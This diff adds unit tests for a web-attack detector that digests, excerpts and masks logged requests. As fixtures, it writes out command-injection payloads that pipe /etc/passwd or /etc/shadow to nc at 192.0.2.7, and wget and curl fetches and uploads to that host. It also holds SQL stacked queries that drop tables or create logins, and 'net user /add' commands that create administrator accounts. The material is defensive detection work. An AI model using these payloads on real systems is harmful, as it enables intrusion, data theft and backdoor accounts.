@@ -391,6 +391,150 @@ describe("webAttackSignal", () => {
     });
   });
 
+  describe("the match starts at the first command or statement of a chain (#4247)", () => {
+    const digest = (target: string) =>
+      inspectRequestFields({ target, referer: "", ua: "" }).inspection?.digest;
+    const shown = (target: string) => webAttackSignal(target)?.matches[0].excerpt ?? "";
+    const START = "GET /page.aspx (host shop.example.test) (ua 'probe')";
+    // The row as an importer writes it, masked the way it is for the AI.
+    const maskedRow = (target: string) => maskForCut(`[match: "${shown(target)}"] ${START}`);
+
+    it.each([
+      ["cd /var/www && ls -la", "cd /home && ls -la"],
+      ["cd /var/www;ls", "cd /home;ls"],
+      ["cd /d C:\\inetpub && dir", "cd /d C:\\backup && dir"],
+      ["tar cz /etc | curl -T - http://192.0.2.7/", "tar cz /srv | curl -T - http://192.0.2.7/"],
+      ["rm /tmp/a;wget http://192.0.2.7/x", "mkdir /tmp/a;wget http://192.0.2.7/x"],
+    ])("in a cmd parameter: %s | %s", (one, two) => {
+      const first = digest(`/up.aspx?cmd=${one}`);
+      expect(first).toMatch(/^[0-9a-f]{16}$/);
+      expect(digest(`/up.aspx?cmd=${two}`)).not.toBe(first);
+      expect(shown(`/up.aspx?cmd=${one}`)).toBe(one);
+      expect(shown(`/up.aspx?cmd=${two}`)).toBe(two);
+      for (const same of [`cmd=${one}&_=1`, `_=9&cmd=${one}`]) {
+        expect(digest(`/up.aspx?${same}`), same).toBe(first);
+      }
+    });
+
+    it.each([
+      ["c=", "cd /var/www;ls -la", "cd /home;ls -la"],
+      ["ip=127.0.0.1", ";cat /etc/passwd|nc 192.0.2.7 4444", ";cat /etc/shadow|nc 192.0.2.7 4444"],
+      ["ip=127.0.0.1", ";id;wget http://192.0.2.7/x", ";uname -a;wget http://192.0.2.7/x"],
+      ["ip=127.0.0.1", ";cd /var/www;ls -la", ";cd /home;ls -la"],
+    ])("in another parameter: %s%s | %s", (param, one, two) => {
+      const first = digest(`/x?${param}${one}`);
+      expect(first).toMatch(/^[0-9a-f]{16}$/);
+      expect(digest(`/x?${param}${two}`)).not.toBe(first);
+      expect(shown(`/x?${param}${one}`)).toBe(one);
+      expect(shown(`/x?${param}${two}`)).toBe(two);
+      for (const same of [`${param}${one}&_=1`, `_=9&${param}${one}`]) {
+        expect(digest(`/x?${same}`), same).toBe(first);
+      }
+    });
+
+    it("text in front of the first separator is still padding", () => {
+      expect(digest("/x?q=aaaa;id;ls")).toBe(digest("/x?q=bbbbbb;id;ls"));
+      expect(shown("/x?q=aaaa;id;ls")).toBe(";id;ls");
+    });
+
+    it("a command in one parameter does not hide the command in the next one", () => {
+      const target = (path: string) => `/x?a=1;id&b=2;curl http://192.0.2.7/${path}`;
+      expect(digest(target("x"))).not.toBe(digest(target("y")));
+    });
+
+    it("keeps the recognised command when the text in front of it is past the length bound", () => {
+      const target = `/x?cmd=${"a".repeat(9000)};wget http://192.0.2.7/x`;
+      expect(shown(target)).toBe(";wget http://192.0.2.7/x");
+    });
+
+    it("blanks in front of a command do not hide it", () => {
+      expect(shown(`/x?cmd=${" ".repeat(9000)}whoami`)).toBe("whoami");
+    });
+
+    it.each([
+      [
+        "1;ALTER TABLE users ADD c int;DROP TABLE logs",
+        "1;ALTER TABLE orders ADD c int;DROP TABLE logs",
+        "1;ALTER TABLE users ADD c int;DROP TABLE logs",
+      ],
+      [
+        "1' OR 1=1;ALTER TABLE users ADD c int;DROP TABLE logs",
+        "1' OR 1=1;ALTER TABLE orders ADD c int;DROP TABLE logs",
+        "' OR 1=1;ALTER TABLE users ADD c int;DROP TABLE logs",
+      ],
+      [
+        "1;CREATE LOGIN bob WITH CHECK_POLICY=OFF;EXEC sp_who",
+        "1;CREATE LOGIN eve WITH CHECK_POLICY=OFF;EXEC sp_who",
+        "1;CREATE LOGIN bob WITH CHECK_POLICY=OFF;EXEC sp_who",
+      ],
+    ])("a structure or account statement in front of a stacked one: %s | %s", (one, two, match) => {
+      const first = digest(`/x?id=${one}`);
+      expect(digest(`/x?id=${two}`)).not.toBe(first);
+      expect(webAttackSignal(`/x?id=${one}`)?.families).toEqual(["sqli"]);
+      expect(shown(`/x?id=${one}`)).toBe(match);
+      expect(digest(`/x?id=${one}&_=1`)).toBe(first);
+    });
+
+    it("a DROP far behind the ALTER is part of the match too", () => {
+      const target = (table: string, dropped: string) =>
+        `/x?id=1;ALTER TABLE ${table} ADD ${"c".repeat(260)} int;DROP TABLE ${dropped}`;
+      const first = digest(target("users", "logs"));
+      expect(digest(target("orders", "logs"))).not.toBe(first);
+      expect(digest(target("users", "audit"))).not.toBe(first);
+    });
+
+    it.each([
+      "cmd=net user bob Zq7Zq7 /add",
+      "cmd=net user /add bob Zq7Zq7",
+      "cmd=C:\\Windows\\System32\\net.exe user bob Zq7Zq7 /add",
+      "exec=net1 user bob Zq7Zq7 /add",
+      "cmd=net localgroup administrators bob /add",
+      "cmd=cd C:\\ & net user bob Zq7Zq7 /ADD",
+    ])("a request that adds an account counts: %s", (query) => {
+      expect(fires(`/up.aspx?${query}`)).toEqual(["cmd"]);
+      expect(digest(`/up.aspx?${query}`)).not.toBe(digest(`/up.aspx?${query.replace("bob", "eve")}`));
+      expect(shown(`/up.aspx?${query}`)).toBe(query.slice(query.indexOf("=") + 1));
+    });
+
+    it.each([
+      "cmd=net user",
+      "cmd=net user bob",
+      "cmd=net user /domain",
+      "cmd=net use",
+      "cmd=dir",
+      "cmd=cd /x",
+      "q=how to run net user bob pw /add",
+    ])("an ordinary value stays quiet: %s", (query) => {
+      expect(fires(`/up.aspx?${query}`)).toEqual([]);
+    });
+
+    it.each([
+      ["a new login", (pad: string) => `id=1;CREATE LOGIN ${pad} WITH PASSWORD='Zq7Zq7Zq7'`],
+      ["a new login, spaced", (pad: string) => `id=1;CREATE LOGIN ${pad} WITH PASSWORD = 'Zq7Zq7Zq7'`],
+      [
+        "a new login in front of EXEC",
+        (pad: string) => `id=1;CREATE LOGIN ${pad} WITH PASSWORD='Zq7Zq7Zq7';EXEC sp_who`,
+      ],
+      ["a value left open", (pad: string) => `id=1;UPDATE users SET a='${pad} password=Zq7Zq7Zq7`],
+      ["a database client", (pad: string) => `cmd=mysql -h ${pad} --password=Zq7Zq7Zq7 -e status`],
+      ["a client in quotes", (pad: string) => `cmd=bash -c "mysql -h ${pad} --password=Zq7Zq7Zq7"`],
+      ["a password behind a colon", (pad: string) => `cmd=cmd /c echo ${pad} password: Zq7Zq7Zq7`],
+      ["an empty password", (pad: string) => `cmd=mysql -h ${pad} --password=`],
+    ])("masking keeps the rest of the row wherever the match is cut: %s", (_what, query) => {
+      for (let pad = 1; pad <= 60; pad++) {
+        const target = `/page.aspx?${query("n".repeat(pad))}`;
+        expect(shown(target).length, target).toBeLessThanOrEqual(60);
+        const row = maskedRow(target);
+        expect(row, target).not.toContain("Zq7");
+        expect(row, target).toContain(START);
+      }
+    });
+
+    it("a command that ends in a drive letter is shown whole", () => {
+      expect(shown("/x?cmd=cmd /c dir C:")).toBe("cmd /c dir C:");
+    });
+  });
+
   it("returns the full match for identity and a bounded, escaped excerpt for display", () => {
     const long = `/x?q=;curl http://evil/${"a".repeat(200)}`;
     const r = webAttackSignal(long)!;
@@ -428,6 +572,12 @@ describe("webAttackSignal", () => {
       `/x?${"&cmd=cmd ".repeat(MAX_FIELD / 9 - 1)}`,
       `/x?q=a${";id ".repeat(MAX_FIELD / 4 - 2)}`,
       "1 or 1=1;drop a".repeat(MAX_FIELD / 15),
+      `/x?q=a${";cd ".repeat(MAX_FIELD / 4 - 2)}`,
+      `/x?q=a${"cd a;".repeat(MAX_FIELD / 5 - 2)};id`,
+      `/x?cmd=${" net user".repeat(MAX_FIELD / 9 - 2)}`,
+      `/x?${"&cmd=net user a".repeat(MAX_FIELD / 15 - 1)}`,
+      `/x?${"&a=;".repeat(MAX_FIELD / 4 - 2)};id`,
+      "1;alter table a;drop b".repeat(MAX_FIELD / 22),
     ];
     for (const shape of shapes) {
       const t0 = performance.now();
